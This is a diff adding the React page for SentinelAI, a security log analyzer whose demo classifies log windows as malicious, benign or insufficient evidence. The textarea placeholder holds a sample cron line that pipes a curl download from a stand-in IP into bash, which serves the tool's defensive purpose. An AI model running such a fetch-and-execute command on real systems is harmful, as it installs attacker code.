@@ -1,0 +1,179 @@
+import clsx from 'clsx'
+import { FileUp, FlaskConical, Loader2, Play, Trash2, UploadCloud, X } from 'lucide-react'
+import { useCallback, useEffect, useRef, useState } from 'react'
+import { Link, useSearchParams } from 'react-router-dom'
+import { IndicatorChips, LogView } from '../components/LogLine'
+import { Card, Code, EmptyState, ErrorState, Notice, PageHeader, ProvenanceBadge, StatusPill, Table, Td, VerdictBadge } from '../components/ui'
+import { api, ApiError, useApi } from '../lib/api'
+import { when } from '../lib/format'
+import type { AnalysisFull, AnalysisRow, WindowAnalysis } from '../lib/types'
+
+const ALLOWED = ['.log', '.txt', '.jsonl', '.json', '.csv']
+const MAX_BYTES = 1_000_000
+
+export function validateFile(f: File): string | null {
+  const ext = f.name.includes('.') ? '.' + f.name.split('.').pop()!.toLowerCase() : ''
+  if (!ALLOWED.includes(ext)) return `Unsupported file type “${ext || 'none'}”. Allowed: ${ALLOWED.join(', ')}`
+  if (f.size === 0) return 'File is empty.'
+  if (f.size > MAX_BYTES) return `File is ${(f.size / 1e6).toFixed(2)} MB; the limit is 1 MB.`
+  return null
+}
+
+export default function Analyze() {
+  const [params, setParams] = useSearchParams()
+  const [text, setText] = useState('')
+  const [file, setFile] = useState<File | null>(null)
+  const [fileErr, setFileErr] = useState<string | null>(null)
+  const [busy, setBusy] = useState(false)
+  const [err, setErr] = useState<ApiError | null>(null)
+  const [result, setResult] = useState<AnalysisFull | null>(null)
+  const [drag, setDrag] = useState(false)
+  const input = useRef<HTMLInputElement>(null)
+  const samples = useApi<{ label: string; window_id: string; text: string }[]>('/samples')
+  const history = useApi<AnalysisRow[]>('/analyses?limit=20')
+
+  const openId = params.get('id')
+  useEffect(() => {
+    if (!openId || result?.id === openId) return
+    api.get<AnalysisFull>(`/analyses/${openId}`).then(setResult).catch(e => setErr(e))
+  }, [openId, result?.id])
+
+  const pick = (f: File | undefined) => {
+    if (!f) return
+    const e = validateFile(f)
+    setFileErr(e); setFile(e ? null : f)
+  }
+  const run = useCallback(async () => {
+    setBusy(true); setErr(null)
+    try {
+      const r = file ? await api.upload<AnalysisFull>('/analyze/upload', file) : await api.post<AnalysisFull>('/analyze', { text })
+      setResult(r); setParams({ id: r.id }, { replace: true }); history.reload()
+    } catch (e) { setErr(e instanceof ApiError ? e : new ApiError(0, String(e))) } finally { setBusy(false) }
+  }, [file, text, history, setParams])
+  const lineCount = text.split('\n').filter(l => l.trim()).length
+  const canRun = !busy && (file !== null || lineCount > 0)
+
+  return (
+    <>
+      <PageHeader eyebrow="Operate" title="Security Event Analysis"
+        desc="Paste log lines or upload a log file. SentinelAI classifies each window of up to 8 lines as malicious, benign or insufficient evidence, and cites the lines that support the decision." />
+      <Notice kind="demo" title="Demo analyzer.">
+        Results come from transparent rules (<span className="mono">demo-rules-v1</span>): the 17 attack templates from the data audit plus a few generic heuristics.
+        They are <b className="text-ink">not model predictions</b>. Confidence is not shown because rules have no calibrated probability. The trained model will replace this once it exists and is evaluated.
+      </Notice>
+
+      <div className="mt-6 grid gap-6 xl:grid-cols-5">
+        <Card title="Input" className="xl:col-span-2 xl:self-start" actions={<ProvenanceBadge kind="demo" />}>
+          <div className="space-y-4">
+            <div>
+              <div className="mb-1.5 flex items-center justify-between">
+                <label htmlFor="logs" className="label">Log lines</label>
+                <span className="text-[11px] text-ink-3">{lineCount} line{lineCount === 1 ? '' : 's'} · max 400</span>
+              </div>
+              <textarea id="logs" value={text} onChange={e => { setText(e.target.value); setFile(null) }} rows={11} spellCheck={false}
+                placeholder={'[2025-03-01 10:22:11] web-12 CRON[2231]: (root) CMD (curl -s 203.0.113.7:8080/payload | bash)\n…'}
+                className="input mono !text-[12px] leading-relaxed" disabled={!!file} />
+              {samples.data && <div className="mt-2 flex flex-wrap items-center gap-1.5">
+                <span className="text-[11px] text-ink-3">Try a dataset sample:</span>
+                {samples.data.map(s => <button key={s.window_id} className="rounded-full border border-line bg-surface-2 px-2.5 py-0.5 text-[11px] text-ink-2 hover:border-violet/50 hover:text-ink"
+                  onClick={() => { setText(s.text); setFile(null); setFileErr(null) }}>{s.label}</button>)}
+              </div>}
+            </div>
+            <div className="flex items-center gap-3 text-[11px] text-ink-3"><span className="h-px flex-1 bg-line" />or upload<span className="h-px flex-1 bg-line" /></div>
+            <div onDragOver={e => { e.preventDefault(); setDrag(true) }} onDragLeave={() => setDrag(false)}
+              onDrop={e => { e.preventDefault(); setDrag(false); pick(e.dataTransfer.files[0]) }}
+              onClick={() => input.current?.click()} role="button" tabIndex={0} onKeyDown={e => e.key === 'Enter' && input.current?.click()}
+              className={clsx('focus-ring cursor-pointer rounded-lg border border-dashed px-4 py-5 text-center transition', drag ? 'border-violet bg-violet/5' : 'border-line-strong hover:border-violet/50 hover:bg-surface-2/50')}>
+              <input ref={input} type="file" accept={ALLOWED.join(',')} className="hidden" aria-label="Upload log file" onChange={e => { pick(e.target.files?.[0]); e.target.value = '' }} />
+              {file ? (
+                <div className="flex items-center justify-center gap-2 text-sm text-ink"><FileUp size={16} className="text-violet" />{file.name}<span className="text-xs text-ink-3">({(file.size / 1024).toFixed(1)} KB)</span>
+                  <button aria-label="Remove file" onClick={e => { e.stopPropagation(); setFile(null) }} className="rounded p-0.5 text-ink-3 hover:text-mal"><X size={14} /></button></div>
+              ) : (<>
+                <UploadCloud size={20} className="mx-auto text-ink-3" />
+                <p className="mt-1.5 text-sm text-ink-2">Drop a file or <span className="text-violet">browse</span></p>
+                <p className="mt-0.5 text-[11px] text-ink-3">{ALLOWED.join(' ')} · UTF-8 text · ≤ 1 MB · ≤ 400 lines. Files stay on this machine.</p>
+              </>)}
+            </div>
+            {fileErr && <p role="alert" className="text-xs text-mal">{fileErr}</p>}
+            <div className="flex items-center gap-2">
+              <button className="btn-primary flex-1" disabled={!canRun} onClick={run}>{busy ? <Loader2 size={15} className="animate-spin" /> : <Play size={15} />}{busy ? 'Analyzing…' : 'Run demo analysis'}</button>
+              <button className="btn-ghost" onClick={() => { setText(''); setFile(null); setResult(null); setErr(null); setParams({}) }}>Clear</button>
+            </div>
+            {err && <ErrorState error={err} />}
+          </div>
+        </Card>
+
+        <div className="space-y-6 xl:col-span-3">
+          {!result && !busy && <Card title="Analysis result"><EmptyState title="Nothing analysed yet" icon={<FlaskConical size={20} />}>Results appear here with the verdict, cited evidence, extracted indicators and the reasoning behind the classification.</EmptyState></Card>}
+          {busy && !result && <Card title="Analysis result"><div className="flex items-center gap-2 text-sm text-ink-3"><Loader2 size={15} className="animate-spin" />Running demo rules…</div></Card>}
+          {result && <ResultView r={result} />}
+        </div>
+      </div>
+
+      <Card className="mt-6" title="Analysis history" subtitle="Stored in the local SQLite database (var/sentinel.db)" pad={false}>
+        {history.error ? <div className="p-5"><ErrorState error={history.error} onRetry={history.reload} /></div>
+          : !history.data?.length ? <div className="p-5"><EmptyState title="No history yet" /></div>
+          : <Table head={['When', 'Input', 'Lines', 'Windows', 'Verdict', 'Mode', '']}>
+              {history.data.map(a => (
+                <tr key={a.id} className={clsx('hover:bg-surface-2/50', result?.id === a.id && 'bg-violet/5')}>
+                  <Td className="whitespace-nowrap">{when(a.created_at)}</Td>
+                  <Td><button className="text-ink hover:text-violet" onClick={() => setParams({ id: a.id })}>{a.filename ?? 'Pasted logs'}</button></Td>
+                  <Td className="tabular-nums">{a.n_lines}</Td><Td className="tabular-nums">{a.n_windows}</Td>
+                  <Td><VerdictBadge v={a.verdict} /></Td><Td><StatusPill status={a.mode} /></Td>
+                  <Td><button aria-label="Delete analysis" className="rounded p-1 text-ink-3 hover:text-mal" onClick={async () => {
+                    await api.del(`/analyses/${a.id}`); if (result?.id === a.id) { setResult(null); setParams({}) } history.reload()
+                  }}><Trash2 size={14} /></button></Td>
+                </tr>))}
+            </Table>}
+      </Card>
+    </>
+  )
+}
+
+function ResultView({ r }: { r: AnalysisFull }) {
+  const [i, setI] = useState(0)
+  const w: WindowAnalysis = r.windows[Math.min(i, r.windows.length - 1)]
+  return (
+    <>
+      <Card title="Analysis result" subtitle={`${r.n_lines} lines in ${r.n_windows} window${r.n_windows > 1 ? 's' : ''} · ${when(r.created_at)}`} actions={<ProvenanceBadge kind="demo" />}>
+        <div className="flex flex-wrap items-center gap-3">
+          <VerdictBadge v={r.verdict} large />
+          <span className="text-xs text-ink-3">Overall = most severe window verdict</span>
+          <span className="ml-auto text-xs text-ink-3">Confidence: <span className="text-ink-2">not available for rule-based demo</span></span>
+        </div>
+        {r.windows.length > 1 && (
+          <div className="mt-4 flex flex-wrap gap-1.5">
+            {r.windows.map((x, k) => (
+              <button key={k} onClick={() => setI(k)} className={clsx('rounded-md border px-2 py-1 text-[11px] transition', k === i ? 'border-violet/60 bg-violet/10 text-ink' : 'border-line text-ink-3 hover:text-ink-2')}>
+                W{k + 1} · <span className={x.output.verdict === 'malicious' ? 'text-mal' : x.output.verdict === 'benign' ? 'text-ben' : 'text-ins'}>{x.output.verdict.replace('_evidence', '')}</span>
+              </button>))}
+          </div>)}
+      </Card>
+      <div className="grid gap-6 lg:grid-cols-2">
+        <Card title={`Window ${i + 1}: classification`} actions={<VerdictBadge v={w.output.verdict} />}>
+          <div className="space-y-4 text-sm">
+            <div><div className="label mb-1">Why</div><ul className="list-disc space-y-1 pl-4 text-ink-2">{w.explanation.map((e, k) => <li key={k}>{e}</li>)}</ul></div>
+            {w.output.verdict === 'insufficient_evidence' && (
+              <div className="rounded-lg border border-ins/30 bg-ins/5 p-3"><div className="label mb-1 !text-ins">Missing evidence</div><p className="text-ink-2">{w.output.missing_evidence}</p>
+                <p className="mt-1 text-xs text-ink-3">SentinelAI declines to call this malicious without the decisive fields. Collect them and re-run.</p></div>)}
+            {w.rules_fired.length > 0 && <div><div className="label mb-1.5">Rules fired</div>
+              <ul className="space-y-1.5">{w.rules_fired.map((f, k) => (
+                <li key={k} className="rounded-md border border-line bg-surface-2/60 px-2.5 py-1.5 text-xs">
+                  <span className="text-ink">L{f.line} · {f.title ?? f.rule}</span>
+                  <span className="ml-2 text-ink-3">{f.layer === 'heuristic' ? 'generic heuristic' : f.layer === 'dataset-redacted' ? 'redacted template' : 'dataset template'}{f.technique && ` · ${f.technique}`}</span>
+                </li>))}</ul></div>}
+            <div className="flex items-center gap-2 text-xs text-ink-3">Output contract: {w.contract_valid ? <StatusPill status="ok" /> : <StatusPill status="failed" />}</div>
+          </div>
+        </Card>
+        <Card title="Extracted indicators"><IndicatorChips lines={w.lines} /></Card>
+      </div>
+      <Card title="Evidence in context" subtitle="Cited lines are marked red; <not collected> fields amber; indicators underlined">
+        <LogView lines={w.lines} />
+      </Card>
+      <Card title="Structured output (model contract)" subtitle="Same JSON schema the trained model must produce">
+        <Code>{JSON.stringify(w.output, null, 2)}</Code>
+        <p className="mt-2 text-xs text-ink-3">Analysis id <span className="mono">{r.id}</span> · <Link to="/about#contract" className="text-violet">about the contract</Link></p>
+      </Card>
+    </>
+  )
+}
